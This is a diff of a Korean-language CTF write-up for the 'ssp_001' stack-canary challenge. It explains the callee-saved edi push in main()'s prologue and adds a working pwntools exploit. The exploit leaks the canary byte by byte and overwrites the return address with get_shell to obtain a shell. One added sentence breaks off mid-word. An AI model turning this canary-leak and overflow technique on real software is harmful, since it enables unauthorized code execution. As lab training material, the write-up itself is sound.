@@ -33,7 +33,39 @@ P를 입력했을 때 작동하는 어셈블리로, 위 코드와 비교해보�
 main() 함수에 선언된 모든 변수들은 값을 넣지 않아 ebp(0xffffd658) 위에 4바이트만 값이 있어야 한다.<br>하지만 ebp 위에 값이 있는 4바이트가 2개가 있는 것을 확인할 수 있다. 왜 그럴까?
 ![main() prologue](33c42b7a04.png)
 main() 함수 프롤로그에서 변수 공간을 만들기 전에 edi를 push한다.
-edi는 
+edi는 calling convention에 언급된 callee-saved 레지스터이기 때문이다.<br>함수 호출 시 덮어써도 되는 레지스터가 있고 안 되는 레지스터가 있는데, edi는 덮어쓸 수 없기에 스택에 push 후 변수 공간을 만든다.
+```python
+from pwn import *
+
+context.arch = 'i386'
+
+# p = process('./ssp_001')
+p = remote(HOST, PORT)
+e = ELF('./ssp_001/ssp_001')
+
+get_shell = p32(e.symbols['get_shell'])
+canary = b''
+
+def leak(idx):
+    p.sendlineafter(b'> ', b'P')
+    p.sendlineafter(b'index : ', str(idx).encode())
+    p.recvuntil(b'is : ')
+    return int(p.recvline().strip(), 16)
+
+for i in range(128, 132):
+    canary += bytes([leak(i)])
+
+payload = (b'A'*0x40) + canary + (b'A' * 8) + get_shell
+
+p.sendlineafter(b'> ', b'E')
+p.sendlineafter(b'Size : ', b'1000')
+p.sendlineafter(b'Name : ', payload)
+p.interactive()
+```
+따라서 카나리 위치는 ebp 오프셋(0x88)에 -4가 아닌 -8로 계산하여 인덱스로 ㄴ
+<empty-block/>
+<empty-block/>
+<empty-block/>
 # Notes
 카나리 관련 익스 시에 함수 프롤로그에 더 추가되는 스택이 있는지 확인한다.
 C언어에 선언되는 변수 순으로 스택에 쌓이지 않기 때문에 해당 변수를 사용하는 코드에 디스어셈블로 확인을 해보자.
